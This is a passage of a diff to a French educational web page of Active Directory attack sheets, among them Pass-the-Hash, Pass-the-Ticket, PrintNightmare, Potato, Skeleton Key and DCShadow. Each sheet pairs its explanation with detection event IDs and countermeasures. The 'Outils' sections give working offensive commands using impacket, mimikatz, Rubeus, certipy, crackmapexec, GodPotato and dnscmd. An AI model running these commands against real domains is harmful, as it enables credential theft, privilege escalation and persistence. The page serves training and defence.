+      <div class="ad-texte">Un simple droit d&rsquo;exécuter <code>xp_dirtree</code> sur un serveur SQL suffit à le faire s&rsquo;authentifier chez nous. Et si ce serveur a des liens de confiance vers d&rsquo;autres instances, on rebondit de lien en lien jusqu&rsquo;à <code>xp_cmdshell</code>.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/mssql-liens.html" title="MSSQL — du xp_dirtree au xp_cmdshell" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/mssql-liens.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La procédure ouvre un chemin UNC avec le compte de service SQL. Les liens de confiance relaient l&rsquo;authentification entre instances — et si la session y a des droits, <code>xp_cmdshell</code> ouvre le shell.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un compte SQL avec <code>EXECUTE</code> — le rôle <code>public</code> suffit pour <code>xp_dirtree</code>.</div>
+      <div class="ad-point"><strong>Butin</strong> : l&rsquo;authentification NTLM du compte de service SQL (souvent élevé), puis des commandes via les liens.</div>
+      <div class="ad-point">Variante : <code>OPENROWSET</code> et l&rsquo;impersonation de logins (<code>EXECUTE AS</code>) pour rebondir sans coercition.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5145</strong> depuis le serveur SQL vers un hôte inattendu ; activation de <code>xp_cmdshell</code> (<strong>15457</strong>).</div>
+      <div class="ad-point"><strong>Parade</strong> : droits SQL minimaux, liens configurés avec des comptes dédiés, <code>xp_cmdshell</code> désactivé.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-mssqlclient domaine/utilisateur:motdepasse@</code> — connecteur MSSQL d&rsquo;Impacket</div>
+      <div class="ad-point">SQLRecon</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-wsus" aria-labelledby="ad-t-wsus" data-panneau="wsus">
       <h2>WSUS</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Par défaut, WSUS parle HTTP (port 8530) à ses clients, sans TLS. Un homme du milieu sert un faux correctif : les clients l&rsquo;installent et l&rsquo;exécutent en SYSTEM. WSUS est déprécié depuis 2024, mais le HTTP reste vivant sur les parcs.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/wsus.html" title="WSUS — la mise à jour forgée" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/wsus.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les clients font confiance à ce que WSUS approuve ; sans TLS, rien ne prouve que la réponse vient de WSUS.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : position sur le sous-réseau + ARP/DNS spoof + redirection NAT du 8530. Déploiement WSUS en HTTP (8530).</div>
+      <div class="ad-point"><strong>Butin</strong> : exécution de code en <code>SYSTEM</code> sur tous les clients qui synchronisent.</div>
+      <div class="ad-point">Depuis CVE-2020-1013, seuls les comptes machine s&rsquo;authentifient — mais l&rsquo;installation forgée, elle, marche toujours.</div>
+      <div class="ad-point">Le durcissement de septembre 2025 (Server 2025) n&rsquo;a supprimé que les binaires SelfUpdate hérités : le HTTP de WSUS n&rsquo;est <strong>pas</strong> bloqué. WSUS est déprécié depuis septembre 2024.</div>
+      <div class="ad-point">Un WSUS en HTTPS reste relayable via un certificat ADCS — voir la fiche ESC17.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Correctifs inconnus installés ; trafic WSUS hors ports 8530/8531 attendus.</div>
+      <div class="ad-point"><strong>Parade</strong> : WSUS en HTTPS avec épingle de certificat, migrer hors WSUS (déprécié).</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PyWSUS (GoSecure), WSUSpect Proxy</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-hash" aria-labelledby="ad-t-pass-the-hash" data-panneau="pass-the-hash">
       <h2>Pass-the-Hash</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avec le hash NTLM d&rsquo;un compte — et sans jamais connaître son mot de passe — on ouvre une session sur une machine. NTLM n&rsquo;utilise jamais le mot de passe en clair : tout repose sur son hash.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/pass-the-hash.html" title="Pass-the-Hash — la session sans le mot de passe" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/pass-the-hash.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La réponse NTLMv2 est calculée à partir du hash NTLM. Le serveur ne peut pas distinguer un client qui tape son mot de passe d&rsquo;un client qui dispose du hash : ils produisent la même réponse.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : le hash NTLM d&rsquo;un compte ayant des droits sur la cible (administrateur local le plus souvent).</div>
+      <div class="ad-point"><strong>Butin</strong> : une session SMB, WMI ou WinRM sur la cible.</div>
+      <div class="ad-point">Variante <strong>Overpass-the-Hash</strong> : le hash sert aussi de clé Kerberos RC4 — voir la fiche dédiée.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4624</strong> de type 3 en NTLM pour un compte qui n&rsquo;utilise jamais NTLM ; <strong>4776</strong> depuis un hôte inattendu.</div>
+      <div class="ad-point"><strong>Parade</strong> : Credential Guard, Restricted Admin pour RDP, comptes admin locaux uniques (LAPS), désactivation progressive de NTLM.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-psexec -hashes :&lt;hash&gt; administrateur dc01.domaine.lab</code></div>
+      <div class="ad-point"><code>crackmapexec smb 10.0.0.10 -u administrateur -H &lt;hash&gt;</code></div>
+      <div class="ad-point">mimikatz <code>sekurlsa::pth /user:administrateur /ntlm:&lt;hash&gt;</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-ticket" aria-labelledby="ad-t-pass-the-ticket" data-panneau="pass-the-ticket">
       <h2>Pass-the-Ticket</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un ticket Kerberos exporté d&rsquo;une machine s&rsquo;injecte dans la mémoire d&rsquo;une autre et s&rsquo;utilise tel quel, jusqu&rsquo;à son expiration. Le ticket n&rsquo;est lié ni à la machine ni à une session : seul compte le fait de le présenter.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/pass-the-ticket.html" title="Pass-the-Ticket — injecter un ticket volé" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/pass-the-ticket.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Pour un ticket de service, le serveur fait confiance à ce qu&rsquo;il arrive à déchiffrer avec sa propre clé. Il ne demande pas au KDC si le ticket a vraiment été émis pour cette machine.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un ticket exporté (ticket de service, ou TGT — mais alors le KDC est sollicité pour chaque TGS).</div>
+      <div class="ad-point"><strong>Limite</strong> : la durée de vie du ticket — 10 heures pour un TGT, souvent moins pour un ticket de service.</div>
+      <div class="ad-point">Différence avec Overpass-the-Hash : là, le hash fabrique un ticket neuf ; ici, on réutilise un ticket existant.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> pour un ticket demandé par une machine et utilisé depuis une autre.</div>
+      <div class="ad-point"><strong>Parade</strong> : Credential Guard, ne pas conserver les TGT en mémoire, sessions sensibles séparées.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>kerberos::ptt ticket.kirbi</code></div>
+      <div class="ad-point"><code>Rubeus ptt /ticket:ticket.kirbi</code></div>
+      <div class="ad-point">Côté Linux : <code>export KRB5CCNAME=ticket.ccache</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-certificate" aria-labelledby="ad-t-pass-the-certificate" data-panneau="pass-the-certificate">
       <h2>Pass-the-Certificate</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un certificat utilisateur avec sa clé privée s&rsquo;utilise comme un identifiant : PKINIT en tire un TGT, et le PAC rend souvent le hash NTLM du compte par la même occasion. Le certificat remplace le mot de passe.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/pass-the-certificate.html" title="Pass-the-Certificate — authentification par certificat" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/pass-the-certificate.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">PKINIT est un mode officiel d&rsquo;authentification Kerberos par certificat (cartes à puce, Windows Hello). Le KDC lui fait la même confiance qu&rsquo;à un mot de passe.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un fichier <code>.pfx</code> avec sa clé privée, émis par une CA du domaine.</div>
+      <div class="ad-point"><strong>Butin</strong> : le TGT du compte, et son hash NTLM (« UnPAC the hash ») si le compte autorise encore RC4.</div>
+      <div class="ad-point">Variante <strong>Schannel</strong> : LDAPS, RDP ou IIS avec le certificat, quand PKINIT n&rsquo;est pas possible.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>certipy auth -pfx admin.pfx -dc-ip 10.0.0.10</code></div>
+      <div class="ad-point">Côté Linux : <code>getnthash.py -key-of-key domaine/administrateur -pfx admin.pfx</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-execution-distante" aria-labelledby="ad-t-execution-distante" data-panneau="execution-distante">
       <h2>Exécution distante</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Administrateur d&rsquo;une machine, on peut y exécuter du code de dix façons : service (PsExec), WMI, WinRM, tâche planifiée, DCOM. Elles laissent des traces très différentes — savoir laquelle choisir est une question d&rsquo;opsec.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/execution-distante.html" title="PsExec — le modèle de l&#39;exécution distante" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/execution-distante.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Les méthodes et leurs traces</h3>
+      <div class="ad-texte">Toutes demandent des droits admin locaux, pas une faille. Le tableau ci-dessous résume ce que chaque méthode laisse sur la machine.</div>
+      <div class="ad-point"><strong>PsExec / service</strong> : <code>7045</code> (service installé) + <code>4697</code>, partages <code>ADMIN$</code> (<strong>5140/5145</strong>). Disque touché.</div>
+      <div class="ad-point"><strong>WMI</strong> : journal <code>WMI-Activity/Operational</code>, <code>4688</code> ; pas de fichier déposé — discret.</div>
+      <div class="ad-point"><strong>Tâche planifiée</strong> : <code>4698</code> (tâche créée), <code>atexec</code> la crée et la supprime.</div>
+      <div class="ad-point"><strong>DCOM</strong> : comme WMI, via MMC20.Application ou ShellWindows.</div>
+      <div class="ad-point"><strong>WinRM</strong> : <code>4624</code> type 3, journaux PowerShell <code>4103/4104</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : LAPS (un mot de passe local par machine), surveillance <code>7045</code>/<code>4697</code>, restreindre WinRM.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>impacket-psexec -hashes :&lt;hash&gt; domaine/administrateur srv01.domaine.lab</code></div>
+      <div class="ad-point"><code>impacket-wmiexec</code>, <code>impacket-atexec</code>, <code>impacket-dcomexec</code></div>
+      <div class="ad-point"><code>crackmapexec winrm srv01.domaine.lab -u administrateur -H &lt;hash&gt; -x whoami</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-potato" aria-labelledby="ad-t-potato" data-panneau="potato">
       <h2>Potato</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avec <code>SeImpersonatePrivilege</code> — typique d&rsquo;un compte de service IIS, SQL ou WinRM — on force un compte plus privilégié, <code>SYSTEM</code>, à s&rsquo;authentifier chez soi. On relaie cette authentification vers un service local, et on ressort avec son jeton.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/potato.html" title="Potato — forcer SYSTEM à se faire emprunter" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/potato.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le privilège d&rsquo;emprunt permet d&rsquo;utiliser le jeton d&rsquo;un client qui s&rsquo;authentifie chez nous. Il suffit de trouver un service qui authentifie <code>SYSTEM</code> à la demande — les familles Potato en ont trouvé plusieurs.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>SeImpersonatePrivilege</code> ou <code>SeAssignPrimaryTokenPrivilege</code> — les comptes de service les ont par défaut.</div>
+      <div class="ad-point"><strong>Butin</strong> : <code>SYSTEM</code> sur la machine, sans faille kernel ni credential.</div>
+      <div class="ad-point">Chaque variante dépend de la version de Windows : <strong>JuicyPotato</strong> (2016/2019), <strong>GodPotato</strong> (2019 et après), <strong>GenericPotato</strong>, <strong>RemotePotato0</strong> (session d&rsquo;un autre utilisateur).</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4624</strong> de type 3 pour <code>SYSTEM</code> depuis <code>localhost</code> ; authentifications locales inhabituelles.</div>
+      <div class="ad-point">Processus inconnus sous un compte de service.</div>
+      <div class="ad-point"><strong>Parade</strong> : retirer le privilège aux services qui n&rsquo;en ont pas besoin.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>GodPotato -cmd &quot;cmd /c whoami&quot;</code></div>
+      <div class="ad-point"><code>GenericPotato</code>, <code>JuicyPotatoNG</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-privileges" aria-labelledby="ad-t-privileges" data-panneau="privileges">
       <h2>Privilèges abusables</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Certains privilèges Windows valent une escalade à eux seuls : <code>SeBackupPrivilege</code> lit tout, <code>ntds.dit</code> compris, <code>SeDebugPrivilege</code> lit la mémoire de LSASS, <code>SeImpersonatePrivilege</code> mène aux Potato. <code>whoami /priv</code> vaut mieux qu&rsquo;un exploit.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/privileges.html" title="Privilèges — trois chemins depuis un compte modeste" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/privileges.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Ces privilèges existent pour les sauvegardes et l&rsquo;administration ; ils ne vérifient pas l&rsquo;intention de celui qui les détient.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un compte — souvent un service — doté de l&rsquo;un de ces privilèges. <code>whoami /priv</code> les liste.</div>
+      <div class="ad-point"><strong>Butin</strong> : administrateur ou <code>SYSTEM</code>, selon le privilège.</div>
+      <div class="ad-point"><code>SeBackupPrivilege</code> sur un <strong>contrôleur de domaine</strong> suffit : ntds.dit tombe sans être Domain Admin.</div>
+      <div class="ad-point"><code>SeLoadDriverPrivilege</code> charge un pilote vulnérable ; <code>SeTakeOwnershipPrivilege</code> prend n&rsquo;importe quel fichier.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4703</strong> : changement de privilèges d&rsquo;un jeton ; <strong>4672</strong> : ouverture avec privilèges spéciaux.</div>
+      <div class="ad-point"><strong>Parade</strong> : <code>whoami /priv</code> sur chaque compte de service, retirer ce qui n&rsquo;est pas nécessaire.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">Référence <strong>Priv2Admin</strong> (hatRiot / token-priv) — tableau des escalades par privilège</div>
+      <div class="ad-point"><code>robocopy /B</code> et <code>diskshadow</code> pour SeBackup, <code>GodPotato</code> pour SeImpersonate</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-groupes-integres" aria-labelledby="ad-t-groupes-integres" data-panneau="groupes-integres">
       <h2>Groupes intégrés</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Certains groupes intégrés semblent anodins et ouvrent la porte du domaine : Backup Operators lit la base du DC, Server Operators pilote ses services, Print Operators charge des pilotes. Les vider vaut une chasse aux failles.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/groupes-integres.html" title="Groupes intégrés — les portes arrière du DC" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/groupes-integres.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Ces groupes héritent de privilèges et de droits d&rsquo;ouverture de session sur les contrôleurs de domaine : ils sont Tier 0, mais rarement surveillés comme tels.</div>
+      <div class="ad-point"><strong>Backup Operators</strong> : <code>SeBackupPrivilege</code> partout, <code>ntds.dit</code> tombe.</div>
+      <div class="ad-point"><strong>Server Operators</strong> : contrôle des services des DC — binaire réécrit, service démarré, SYSTEM.</div>
+      <div class="ad-point"><strong>Print Operators</strong> : <code>SeLoadDriverPrivilege</code> sur les DC — pilote malveillant.</div>
+      <div class="ad-point"><strong>DNSAdmins</strong> : <code>dnscmd /config /serverlevelplugindll</code> — une DLL chargée par le service DNS du DC.</div>
+      <div class="ad-point"><strong>Hyper-V Administrators</strong> : lecture de la mémoire des VM — dump d&rsquo;un DC virtuel.</div>
+      <h3>Pour mémoire</h3>
+      <div class="ad-point"><strong>Account Operators</strong> ne touche pas aux comptes protégés (AdminSDHolder les en exclut) : c&rsquo;est l&rsquo;exception à connaître.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4728</strong> / <strong>4756</strong> sur ces groupes ; <strong>4624</strong> sur un DC pour un compte de ces groupes.</div>
+      <div class="ad-point"><strong>Parade</strong> : les vider, les surveiller comme Domain Admins.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PowerView <code>Get-DomainGroupMember -Identity &quot;Backup Operators&quot; -Recurse</code></div>
+      <div class="ad-point"><code>dnscmd dc01.domaine.lab /config /serverlevelplugindll \\hôte\mal.dll</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-printnightmare" aria-labelledby="ad-t-printnightmare" data-panneau="printnightmare">
       <h2>PrintNightmare</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le service Spooler accepte qu&rsquo;un utilisateur authentifié lui fasse charger un pilote d&rsquo;impression — donc une DLL de notre choix, prise sur un partage. Il la charge en SYSTEM, à distance.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/printnightmare.html" title="PrintNightmare — une DLL pour le spooler" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/printnightmare.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">CVE-2021-34527 : la validation du chemin du pilote peut être contournée, selon la configuration du serveur. Un compte ordinaire — même un compte machine — suffit.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un compte authentifié, spooler actif sur la cible — actif par défaut sur les DC.</div>
+      <div class="ad-point"><strong>Butin</strong> : exécution de code en <code>SYSTEM</code>, à distance.</div>
+      <div class="ad-point">À ne pas confondre avec <strong>PrinterBug</strong> : même service spooler, mais là-bas on ne fait que forcer une authentification NTLM.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5145</strong> sur <code>spoolss</code> ; journal <code>Microsoft-Windows-PrintService</code> (chargement de pilotes).</div>
+      <div class="ad-point">Pilotes inattendus dans <code>C:\Windows\System32\spool\drivers\w32x86</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : correctifs de 2021, <code>RestrictDriverInstallationToAdministrators</code>, arrêter le spooler partout où il est inutile.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PoC publics multiples depuis juin-juillet 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-uac-bypass" aria-labelledby="ad-t-uac-bypass" data-panneau="uac-bypass">
       <h2>Contournement d&#39;UAC</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Sur un poste où notre compte est administrateur local (mode « approbation d&rsquo;admin »), certains outils Windows signés s&rsquo;exécutent élevés sans prompt : <code>fodhelper</code>, <code>computerdefaults</code>. On pose une clé de registre, on les déclenche — et le processus est élevé.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/uac-bypass.html" title="UAC — s&#39;élever sans prompt" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/uac-bypass.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">UAC est une barrière de confort, pas une frontière de sécurité — Microsoft le dit lui-même. Ces outils auto-élevés lisent des paramètres que l&rsquo;utilisateur standard peut écrire.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur local <strong>non élevé</strong> (mode approbation). Pour un utilisateur standard, ça ne marche pas : le dire d&rsquo;abord.</div>
+      <div class="ad-point"><strong>Butin</strong> : un processus élevé, sur la machine seulement.</div>
+      <div class="ad-point">Méthodes classiques : <code>fodhelper</code>, <code>computerdefaults</code> (clés <code>ms-settings</code>), <code>eventvwr</code> (ancienne), et le répertoire <strong>UACME</strong> qui en recense des dizaines.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4688</strong> avec <code>fodhelper.exe</code> en processus parent ; écritures de clés <code>ms-settings</code> dans HKCU.</div>
+      <div class="ad-point"><strong>Parade</strong> : UAC au maximum ne bloque pas tout — traiter les admins locaux comme des admins, restreindre les comptes.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">Répertoire <strong>UACME</strong> — référence des méthodes par version de Windows</div>
+      <div class="ad-point">PowerUp (<code>Invoke-AllChecks</code>) signale les pistes locales</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-skeleton-key" aria-labelledby="ad-t-skeleton-key" data-panneau="skeleton-key">
       <h2>Skeleton Key</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Une fois administrateur du domaine, on injecte un correctif dans la mémoire de LSASS sur le contrôleur de domaine : tous les comptes acceptent désormais un mot de passe passe-partout, en plus du leur. Rien n&rsquo;est écrit sur le disque.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/skeleton-key.html" title="Skeleton Key — un mot de passe pour tous" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/skeleton-key.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le patch ajoute une clé dans le processus d&rsquo;authentification du DC. Il vit en mémoire : il disparaît au redémarrage, mais entre-temps il ouvre tout le domaine.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur du domaine et exécuter du code sur un contrôleur de domaine.</div>
+      <div class="ad-point"><strong>Butin</strong> : un mot de passe universel, valable sur tous les comptes du domaine.</div>
+      <div class="ad-point"><strong>Limites</strong> : disparaît au redémarrage du DC, et ne fournit que du RC4 — les comptes « AES only » refusent.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> avec un <code>etype</code> 0x17 (RC4) pour un compte qui possède une clé AES : signature du patch.</div>
+      <div class="ad-point">Injections dans LSASS : journal Sysmon, accès au processus.</div>
+      <div class="ad-point"><strong>Parade</strong> : Credential Guard sur les DC, redémarrer les DC après incident, détection d&rsquo;injection.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>misc::skeleton</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dcshadow" aria-labelledby="ad-t-dcshadow" data-panneau="dcshadow">
       <h2>DCShadow</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">On fait temporairement passer une machine contrôlée pour un contrôleur de domaine, et on lui fait « répliquer » vers un vrai DC la modification de notre choix : SID History, SPN, mot de passe. Le journal désigne un DC, pas un attaquant.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/dcshadow.html" title="DCShadow — modifier l&#39;annuaire comme un DC" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/dcshadow.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La réplication est poussée par les DC entre eux. Un faux DC avec les bons droits est accepté comme source : la modification ne passe pas par une écriture LDAP, et ne laisse pas de trace d&rsquo;écriture.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur du domaine, et administrateur local sur la machine qui joue le faux DC.</div>
+      <div class="ad-point"><strong>Butin</strong> : n&rsquo;importe quel attribut de n&rsquo;importe quel objet — persistance, escalade, destruction.</div>
+      <div class="ad-point">Le journal <strong>5136</strong> désigne alors un compte machine comme auteur : difficile à distinguer d&rsquo;une vraie réplication.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Enregistrement d&rsquo;un enregistrement SRV <code>_ldap._tcp</code> par un hôte qui n&rsquo;est pas un DC.</div>
+      <div class="ad-point"><strong>5136</strong> dont l&rsquo;auteur est un compte machine inconnu ; détection dédiée de Defender for Identity.</div>
+      <div class="ad-point"><strong>Parade</strong> : surveiller les objets ordinateurs, segmenter le réseau de réplication.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>lsadump::dcshadow</code> — deux instances : l&rsquo;une enregistre, l&rsquo;autre pousse.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adminsdholder" aria-labelledby="ad-t-adminsdholder" data-panneau="adminsdholder">
       <h2>AdminSDHolder</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Toutes les heures, le DC réapplique aux comptes et groupes protégés les droits de l&rsquo;objet AdminSDHolder. Un droit ajouté sur cet objet se retrouve donc sur tous les comptes administrateurs — et revient sans cesse, même après nettoyage.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/adminsdholder.html" title="AdminSDHolder — les droits qui reviennent" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/adminsdholder.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le mécanisme existe pour protéger les comptes sensibles : si leurs droits sont réduits, SDProp les restaure. Il ne filtre pas les droits ajoutés par un attaquant.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un droit d&rsquo;écriture sur l&rsquo;objet <code>AdminSDHolder</code> (situé dans la conteneur <code>System</code> du domaine).</div>
+      <div class="ad-point"><strong>Butin</strong> : un contrôle durable de tous les comptes protégés — Domain Admins, Administrators, etc.</div>
+      <div class="ad-point">C&rsquo;est aussi une cause classique de « droits qui disparaissent » pour les équipes d&rsquo;admin : tout modification se répercute.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur la DACL de <code>AdminSDHolder</code> — toute modification de cet objet est suspecte.</div>
+      <div class="ad-point">Changements de droits sur les comptes protégés, toutes les heures (SDProp).</div>
+      <div class="ad-point"><strong>Parade</strong> : auditer cet objet, alerter sur toute écriture, comparer les droits des comptes protégés à une liste de référence.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetIdentity AdminSDHolder -PrincipalIdentity utilisateur -Rights All</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-sid-history" aria-labelledby="ad-t-sid-history" data-panneau="sid-history">
       <h2>SID History</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">L&rsquo;attribut <code>SID History</code> d&rsquo;un compte liste des identifiants d&rsquo;un autre domaine, ajoutés à chaque ticket. Avec les droits suffisants, on y inscrit le SID d&rsquo;un groupe privilégié : le compte accède à tout, sans être membre de rien.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/sid-history.html" title="SID History — des droits hérités d&#39;un autre domaine" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/sid-history.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
